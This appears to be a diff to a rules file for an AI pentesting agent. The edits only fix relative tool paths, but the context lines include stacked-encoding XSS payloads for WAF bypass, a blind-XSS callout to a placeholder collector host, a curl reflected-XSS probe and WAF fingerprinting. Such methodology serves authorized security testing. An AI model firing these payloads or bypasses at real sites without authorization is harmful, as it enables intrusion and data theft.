@@ -318,7 +318,7 @@ Never mark a vuln class "tested" after a single payload family. Minimum baseline
 3. **Encodings:** raw, URL, double-URL, unicode escape, HTML-entity, mixed-case / separator insertion, **and stacked** (multiple encodings in the same payload, e.g. `html-entity+url` → `%26lt%3Bscript%26gt%3B`, `unicode-escape+url`, `base64+url`). WAFs typically decode once; targets decode twice — stacking beats the gap. For a worked triple-stack (Akamai bypass, HTML-entity + URL + Unicode) see the "Stacked-encoding DOM XSS" payload in `rules/payloads.md`.
 4. **Bypasses:** parser differential, alternate delimiters, allowlist confusion, host normalization.
 
-If fewer than 30 meaningful combinations were attempted on a P1 surface, the class is not exhausted. `uv run python3 ../tools/intel_engine.py matrix <class>` generates the starting combinations; `uv run python3 ../tools/brain.py record <target> recon "coverage-<class>" "<cells tested>"` persists what was covered.
+If fewer than 30 meaningful combinations were attempted on a P1 surface, the class is not exhausted. `uv run python3 ../../tools/intel_engine.py matrix <class>` generates the starting combinations; `uv run python3 ../../tools/brain.py record <target> recon "coverage-<class>" "<cells tested>"` persists what was covered.
 
 ## Rule 25: DIFFERENTIAL TESTING OVER SINGLE RESPONSES
 
@@ -3939,7 +3939,7 @@ Use `<script src=https://YOUR_XSS_HUNTER>` or `"><img src=x onerror=fetch('https
 **Quick start** (from the pentest-agents repo root):
 
 ```bash
-../tools/camofox_ctl.sh start
+../../tools/camofox_ctl.sh start
 TAB=$(curl -sS -X POST http://localhost:9377/tabs \
   -H 'Content-Type: application/json' \
   -d '{"userId":"hunter","sessionKey":"target1","url":"https://target.example.com"}' \
@@ -3947,7 +3947,7 @@ TAB=$(curl -sS -X POST http://localhost:9377/tabs \
 curl -sS "http://localhost:9377/tabs/$TAB/snapshot?userId=hunter" | jq -r .snapshot
 curl -sS "http://localhost:9377/tabs/$TAB/screenshot?userId=hunter&fullPage=true" \
   -o evidence/step_1_target.png
-../tools/camofox_ctl.sh stop
+../../tools/camofox_ctl.sh stop
 ```
 
 **Prefer dispatching** `browser-stealth-agent` via `Agent(subagent_type: "browser-stealth-agent", ...)` for any multi-step stealth interaction. It handles the lifecycle, tab management, and evidence capture conventions for you.
@@ -4105,7 +4105,7 @@ curl -s "https://TARGET/search?q=<script>alert(1)</script>" | head -c 1000
 wafw00f https://TARGET 2>/dev/null
 ```
 
-Record in brain: `uv run python3 ../tools/brain.py record <target> waf "<waf_name>" "<version if visible>"`
+Record in brain: `uv run python3 ../../tools/brain.py record <target> waf "<waf_name>" "<version if visible>"`
 
 ## The Bypass Ladder
 
